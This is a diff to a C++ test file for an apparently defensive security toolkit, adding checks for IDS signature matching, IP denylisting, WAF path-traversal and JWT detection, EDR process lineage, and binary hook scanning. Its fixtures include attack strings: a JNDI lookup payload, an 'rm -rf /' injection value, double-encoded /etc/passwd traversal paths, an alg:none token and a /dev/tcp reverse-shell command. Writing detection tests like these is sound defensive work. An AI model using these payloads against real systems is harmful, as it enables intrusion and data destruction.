@@ -6,6 +6,12 @@
 #include <string>
 #include <vector>
 
+#include "modules/04_ids_ips/signature_matcher.hpp"
+#include "modules/04_ids_ips/xdp_packet_dropper.hpp"
+#include "modules/05_waf/api_logic_inspector.hpp"
+#include "modules/06_edr/process_tracker.hpp"
+#include "modules/07_epp_ngav/binary_pe_parser.hpp"
+#include "modules/11_rasp/memory_hook_guard.hpp"
 #include "modules/11_rasp/sql_interceptor.hpp"
 #include "modules/13_ddos/syn_flood_guard.hpp"
 #include "modules/13_ddos/udp_rate_limiter.hpp"
@@ -53,17 +59,17 @@ void append_le32(std::vector<uint8_t> &out, uint32_t v)
 std::vector<uint8_t> make_zip_entry(const std::string &name, uint32_t comp_size, uint32_t uncomp_size)
 {
     std::vector<uint8_t> buf;
-    append_le32(buf, 0x04034b50U); // Local file header signature
-    append_le16(buf, 20);          // Version needed
-    append_le16(buf, 0);           // Flags
-    append_le16(buf, 8);           // Deflate
-    append_le16(buf, 0);           // Mod time
-    append_le16(buf, 0);           // Mod date
-    append_le32(buf, 0x12345678U); // CRC32
+    append_le32(buf, 0x04034b50U);
+    append_le16(buf, 20);
+    append_le16(buf, 0);
+    append_le16(buf, 8);
+    append_le16(buf, 0);
+    append_le16(buf, 0);
+    append_le32(buf, 0x12345678U);
     append_le32(buf, comp_size);
     append_le32(buf, uncomp_size);
     append_le16(buf, static_cast<uint16_t>(name.size()));
-    append_le16(buf, 0); // Extra len
+    append_le16(buf, 0);
     buf.insert(buf.end(), name.begin(), name.end());
     buf.resize(buf.size() + comp_size, 0x41);
     return buf;
@@ -83,8 +89,7 @@ int main()
                      "ModbusParser valid FC=0x05");
 
         const uint8_t truncated[12] = {0x00, 0x07, 0x00, 0x00, 0x00, 0x20, 0x01, 0x05, 0x00, 0x10, 0xFF, 0x00};
-        auto f_trunc = parser.parse_mbap(truncated, sizeof(truncated));
-        require_cond(!f_trunc.valid, "ModbusParser rejects truncated MBAP length");
+        require_cond(!parser.parse_mbap(truncated, sizeof(truncated)).valid, "ModbusParser rejects truncated MBAP length");
 
         const uint8_t bad_proto[8] = {0x00, 0x01, 0x00, 0x02, 0x00, 0x02, 0x01, 0x03};
         require_cond(!parser.parse_mbap(bad_proto, sizeof(bad_proto)).valid,
@@ -240,7 +245,6 @@ int main()
         require_cond(!bs.scan_for_rootkit_signatures(benign.data(), benign.size(), finding),
                      "BackdoorScanner allows benign firmware image");
 
-        // UTF-16LE "BlackLotus"
         std::vector<uint8_t> u16_buf(128, 0x00);
         const char *pat = "BlackLotus";
         for (size_t i = 0; i < 10; ++i)
@@ -251,21 +255,19 @@ int main()
         require_cond(bs.scan_for_rootkit_signatures(u16_buf.data(), u16_buf.size(), finding),
                      "BackdoorScanner detects UTF-16LE BlackLotus signature");
 
-        // Malicious PE section ".smmhook"
         std::vector<uint8_t> pe(512, 0x00);
         pe[0] = 'M';
         pe[1] = 'Z';
-        pe[60] = 0x80; // e_lfanew = 0x80
+        pe[60] = 0x80;
         pe[0x80] = 'P';
         pe[0x81] = 'E';
-        pe[0x80 + 6] = 1;  // NumberOfSections = 1
-        pe[0x80 + 20] = 0; // SizeOfOptionalHeader = 0
+        pe[0x80 + 6] = 1;
+        pe[0x80 + 20] = 0;
         const char *sec = ".smmhook";
         std::memcpy(pe.data() + 0x80 + 24, sec, 8);
         require_cond(bs.scan_for_rootkit_signatures(pe.data(), pe.size(), finding),
                      "BackdoorScanner detects rogue PE .smmhook section");
 
-        // High-entropy 8192-byte packed payload (xorshift32)
         std::vector<uint8_t> high_ent(8192);
         uint32_t rng = 0x9E3779B9U;
         for (size_t i = 0; i < high_ent.size(); ++i)
@@ -279,11 +281,101 @@ int main()
                      "BackdoorScanner detects >=7.85 bits/byte high-entropy packed blob");
     }
 
+    // 9. SignatureMatcher & XDPPacketDropper (04_ids_ips)
+    {
+        sentinel::modules::ids_ips::SignatureMatcher sm;
+        sm.register_signature({"SIG-LOW", "Low Weight Noise", 0, "JNDI", 0.25f});
+        float w = 0.0f;
+        std::string name;
+        require_cond(sm.match(8080, "GET /?x=${JNDI:ldap://evil}", w, name) && w > 0.90f,
+                     "SignatureMatcher returns highest-weight case-insensitive match");
+        require_cond(!sm.match(80, "GET /health HTTP/1.1", w, name),
+                     "SignatureMatcher ignores benign HTTP traffic");
+
+        sentinel::modules::ids_ips::XDPPacketDropper dropper;
+        require_cond(!dropper.enforce_drop("not_an_ip; rm -rf /"),
+                     "XDPPacketDropper rejects malformed non-IP string");
+        require_cond(dropper.enforce_drop("203.0.113.45") && dropper.is_dropped("203.0.113.45"),
+                     "XDPPacketDropper enforces valid IPv4 denylist");
+        require_cond(dropper.enforce_drop("2001:db8::1") && dropper.is_dropped("2001:db8::1"),
+                     "XDPPacketDropper enforces valid IPv6 denylist");
+        require_cond(dropper.active_drop_count() == 2,
+                     "XDPPacketDropper tracks exact denylist count");
+    }
+
+    // 10. APILogicInspector (05_waf)
+    {
+        sentinel::modules::waf::APILogicInspector waf;
+        require_cond(waf.detect_path_traversal("/static/%2E%2E%2Fetc/passwd"),
+                     "APILogicInspector catches uppercase %2E%2E%2F");
+        require_cond(waf.detect_path_traversal("/static/%252e%252e%252fetc/passwd"),
+                     "APILogicInspector catches double-encoded %252e");
+        require_cond(waf.detect_path_traversal("/api/..;/admin"),
+                     "APILogicInspector catches matrix-param ..; traversal");
+        require_cond(!waf.detect_path_traversal("/api/v1/fleet/nodes"),
+                     "APILogicInspector allows clean API path");
+        require_cond(waf.detect_bola_idor("/api/v1/users/42", "Bearer eyJhbGciOiJub25lIn0.e30."),
+                     "APILogicInspector blocks alg:none JWT on user route");
+        require_cond(!waf.detect_bola_idor("/api/v1/users/42", "Bearer eyJhbGciOiJFZERTQSJ9.valid_signed_payload"),
+                     "APILogicInspector allows signed Bearer token");
+    }
+
+    // 11. ProcessTracker (06_edr)
+    {
+        sentinel::modules::edr::ProcessTracker pt;
+        pt.register_process(100, 1, "nginx", "/usr/sbin/nginx");
+        pt.register_process(101, 100, "python3", "python3 app.py");
+        pt.register_process(102, 101, "bash", "bash -c id");
+        std::string reason;
+        require_cond(pt.is_suspicious_lineage(102, reason),
+                     "ProcessTracker catches 2-hop nginx -> python3 -> bash");
+
+        pt.register_process(200, 201, "sh", "sh -i");
+        pt.register_process(201, 200, "helper", "helper");
+        require_cond(!pt.is_suspicious_lineage(200, reason),
+                     "ProcessTracker handles cyclic PID/PPID safely without hanging");
+
+        pt.register_process(300, 1, "worker", "bash -c 'cat < /dev/tcp/10.0.0.1/4444'");
+        require_cond(pt.is_suspicious_lineage(300, reason),
+                     "ProcessTracker flags /dev/tcp/ reverse-shell cmdline");
+    }
+
+    // 12. BinaryPEParser (07_epp_ngav) & MemoryHookGuard (11_rasp)
+    {
+        sentinel::modules::epp_ngav::BinaryPEParser bp;
+        std::string finding;
+
+        std::vector<uint8_t> elf(64, 0x00);
+        elf[0] = 0x7F; elf[1] = 'E'; elf[2] = 'L'; elf[3] = 'F';
+        elf[4] = 2; elf[16] = 3; elf[18] = 0x3E;
+        require_cond(bp.inspect_binary_header(elf.data(), elf.size(), finding) &&
+                         finding.find("ELF64") != std::string::npos,
+                     "BinaryPEParser parses ELF64 x86_64 header");
+
+        std::vector<uint8_t> trunc_mz(64, 0x00);
+        trunc_mz[0] = 'M'; trunc_mz[1] = 'Z'; trunc_mz[60] = 0x3C;
+        require_cond(!bp.inspect_binary_header(trunc_mz.data(), trunc_mz.size(), finding),
+                     "BinaryPEParser rejects truncated/non-PE MZ header safely");
+
+        sentinel::modules::rasp::MemoryHookGuard mhg;
+        const uint8_t one_ff[1] = {0xFF};
+        require_cond(!mhg.detect_function_hook(one_ff, 1),
+                     "MemoryHookGuard bounds-checks 1-byte 0xFF without OOB read");
+
+        const uint8_t endbr_jmp[9] = {0xF3, 0x0F, 0x1E, 0xFA, 0xE9, 0x11, 0x22, 0x33, 0x44};
+        require_cond(mhg.detect_function_hook(endbr_jmp, sizeof(endbr_jmp)),
+                     "MemoryHookGuard catches 0xE9 hook placed after ENDBR64");
+
+        const uint8_t clean_fn[8] = {0xF3, 0x0F, 0x1E, 0xFA, 0x55, 0x48, 0x89, 0xE5};
+        require_cond(!mhg.detect_function_hook(clean_fn, sizeof(clean_fn)),
+                     "MemoryHookGuard allows clean ENDBR64+prologue");
+    }
+
     if (g_failures != 0)
     {
         std::cerr << "[-] TestModulesHardened FAILED checks: " << g_failures << std::endl;
         return 1;
     }
-    std::cout << "[+] TestModulesHardened: ALL Wave D1/D2 module assertions PASSED." << std::endl;
+    std::cout << "[+] TestModulesHardened: ALL Wave D1/D2/D3 module assertions PASSED." << std::endl;
     return 0;
 }
